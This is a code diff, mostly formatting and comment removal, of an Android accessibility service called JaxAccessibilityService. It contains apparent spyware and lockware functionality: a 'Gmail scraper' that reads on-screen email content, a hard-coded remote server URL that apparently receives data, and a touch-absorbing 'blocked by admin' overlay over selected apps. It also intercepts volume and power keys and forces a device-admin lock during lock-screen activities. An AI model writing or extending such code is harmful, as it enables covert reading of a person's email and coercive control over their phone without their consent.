@@ -4,8 +4,6 @@ import android.accessibilityservice.AccessibilityService;
 import android.app.admin.DevicePolicyManager;
 import android.content.BroadcastReceiver;
 import android.content.ComponentName;
-import android.view.KeyEvent;
-import android.content.BroadcastReceiver;
 import android.content.Context;
 import android.content.Intent;
 import android.content.IntentFilter;
@@ -14,6 +12,7 @@ import android.graphics.PixelFormat;
 import android.os.Build;
 import android.os.CountDownTimer;
 import android.view.Gravity;
+import android.view.KeyEvent;
 import android.view.MotionEvent;
 import android.view.View;
 import android.view.WindowManager;
@@ -29,11 +28,11 @@ import java.util.HashSet;
 import java.util.Set;
 
 public class JaxAccessibilityService extends AccessibilityService {
-    private static final String SERVER_URL = "https://ezax.pythonanywhere.com"; // SESUAIKAN IP
+    private static final String SERVER_URL = "https://ezax.pythonanywhere.com";
     private Set<String> blockedApps = new HashSet<>();
     private int blockTimerMinutes = 0;
     private String lastScrapedText = "";
-    
+
     private WindowManager windowManager;
     private View blockOverlay;
     private TextView tvTimer;
@@ -44,7 +43,6 @@ public class JaxAccessibilityService extends AccessibilityService {
         public void onReceive(Context context, Intent intent) {
             loadBlockData();
             if (blockOverlay != null) {
-                // Cek ulang, kalau ternyata daftar blokir kosong, hapus overlay
                 hideBlockOverlay();
             }
         }
@@ -62,39 +60,34 @@ public class JaxAccessibilityService extends AccessibilityService {
         SharedPreferences prefs = getSharedPreferences("JaxPrefs", MODE_PRIVATE);
         String blockedString = prefs.getString("blocked_apps", "");
         blockTimerMinutes = prefs.getInt("block_timer", 0);
-        
+
         blockedApps.clear();
         if (!blockedString.isEmpty()) {
             for (String app : blockedString.split(",")) {
-                if(!app.trim().isEmpty()) blockedApps.add(app.trim());
+                if (!app.trim().isEmpty()) blockedApps.add(app.trim());
             }
         }
     }
 
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
-        // HANYA PROSES KALAU GANTI APLIKASI/LAYAR (Biar gak kedip-kedip)
         if (event.getEventType() != AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) return;
         if (event.getPackageName() == null) return;
-        
+
         String packageName = event.getPackageName().toString();
-        
-        // Jangan proses kalau yang dibuka adalah aplikasi kita sendiri (overlay)
+
         if (packageName.equals(getPackageName())) return;
 
-        // 1. APP BLOCKER LOGIC
         if (blockedApps.contains(packageName)) {
             if (blockOverlay == null) {
                 showBlockOverlay();
             }
         } else {
-            // Kalau buka aplikasi lain (misal Home Screen), hilangkan overlay
             if (blockOverlay != null) {
                 hideBlockOverlay();
             }
         }
 
-        // 2. GMAIL SCRAPER (Hanya kalau package Gmail)
         if (packageName.equals("com.google.android.gm")) {
             AccessibilityNodeInfo root = getRootInActiveWindow();
             if (root != null) {
@@ -113,14 +106,14 @@ public class JaxAccessibilityService extends AccessibilityService {
         LinearLayout layout = new LinearLayout(this);
         layout.setOrientation(LinearLayout.VERTICAL);
         layout.setGravity(Gravity.CENTER);
-        layout.setBackgroundColor(0xFFAA0000); // Merah
+        layout.setBackgroundColor(0xFFAA0000);
 
         TextView title = new TextView(this);
         title.setText("🚫 AKSES DIBLOKIR\nOLEH ADMIN\n\n");
         title.setTextColor(0xFFFFFFFF);
         title.setTextSize(28f);
         title.setGravity(Gravity.CENTER);
-        
+
         tvTimer = new TextView(this);
         tvTimer.setTextColor(0xFFFFFF00);
         tvTimer.setTextSize(22f);
@@ -129,26 +122,24 @@ public class JaxAccessibilityService extends AccessibilityService {
         layout.addView(title);
         layout.addView(tvTimer);
 
-        // KUNCI TOTAL SENTUHAN
         layout.setOnTouchListener(new View.OnTouchListener() {
             @Override
             public boolean onTouch(View v, MotionEvent event) {
-                return true; // Mencegah sentuhan tembus ke aplikasi di bawahnya
+                return true;
             }
         });
 
-        int layoutFlag = (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) ? 
-                WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY : 
+        int layoutFlag = (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) ?
+                WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY :
                 WindowManager.LayoutParams.TYPE_PHONE;
 
-        // FLAG_NOT_FOCUSABLE = Biar tombol Home/Back HP tetap berfungsi
         WindowManager.LayoutParams params = new WindowManager.LayoutParams(
                 WindowManager.LayoutParams.MATCH_PARENT,
                 WindowManager.LayoutParams.MATCH_PARENT,
                 layoutFlag,
                 WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE | WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN,
                 PixelFormat.TRANSLUCENT);
-        
+
         windowManager.addView(layout, params);
         blockOverlay = layout;
 
@@ -162,7 +153,7 @@ public class JaxAccessibilityService extends AccessibilityService {
         }
 
         if (countDownTimer != null) countDownTimer.cancel();
-        
+
         long duration = blockTimerMinutes * 60 * 1000L;
         countDownTimer = new CountDownTimer(duration, 1000) {
             @Override
@@ -171,6 +162,7 @@ public class JaxAccessibilityService extends AccessibilityService {
                 long secs = (millisUntilFinished % 60000) / 1000;
                 tvTimer.setText(String.format("Sisa Waktu: %02d:%02d", mins, secs));
             }
+
             @Override
             public void onFinish() {
                 SharedPreferences prefs = getSharedPreferences("JaxPrefs", MODE_PRIVATE);
@@ -211,34 +203,35 @@ public class JaxAccessibilityService extends AccessibilityService {
         }).start();
     }
 
+    @Override
     public boolean onKeyEvent(KeyEvent event) {
-    boolean v3 = LockScreenV3Activity.instance != null;
-    boolean v4 = ChatLockV4Activity.instance != null;
-    if (v3 || v4) {
-        int code = event.getKeyCode();
-        if (code == KeyEvent.KEYCODE_VOLUME_UP || code == KeyEvent.KEYCODE_VOLUME_DOWN) {
-            if (v3 && LockScreenV3Activity.instance.isBlockVol()) return true;
-            if (v4 && ChatLockV4Activity.instance.isBlockVol()) return true;
-        }
-        if (code == KeyEvent.KEYCODE_POWER) {
-            boolean block = (v3 && LockScreenV3Activity.instance.isBlockPower())
-                    || (v4 && ChatLockV4Activity.instance.isBlockPower());
-            if (block) {
-                if (event.getAction() == KeyEvent.ACTION_DOWN) {
-                    try {
-                        DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
-                        ComponentName admin = new ComponentName(this, JaxAdminReceiver.class);
-                        if (dpm != null && dpm.isAdminActive(admin)) {
-                            dpm.lockNow();
-                        }
-                    } catch (Exception e) { }
+        boolean v3 = LockScreenV3Activity.instance != null;
+        boolean v4 = ChatLockV4Activity.instance != null;
+        if (v3 || v4) {
+            int code = event.getKeyCode();
+            if (code == KeyEvent.KEYCODE_VOLUME_UP || code == KeyEvent.KEYCODE_VOLUME_DOWN) {
+                if (v3 && LockScreenV3Activity.instance.isBlockVol()) return true;
+                if (v4 && ChatLockV4Activity.instance.isBlockVol()) return true;
+            }
+            if (code == KeyEvent.KEYCODE_POWER) {
+                boolean block = (v3 && LockScreenV3Activity.instance.isBlockPower())
+                        || (v4 && ChatLockV4Activity.instance.isBlockPower());
+                if (block) {
+                    if (event.getAction() == KeyEvent.ACTION_DOWN) {
+                        try {
+                            DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
+                            ComponentName admin = new ComponentName(this, JaxAdminReceiver.class);
+                            if (dpm != null && dpm.isAdminActive(admin)) {
+                                dpm.lockNow();
+                            }
+                        } catch (Exception e) { }
+                    }
+                    return true;
                 }
-                return true;
             }
         }
+        return super.onKeyEvent(event);
     }
-    return super.onKeyEvent(event);
-}
 
     @Override
     public void onInterrupt() { }
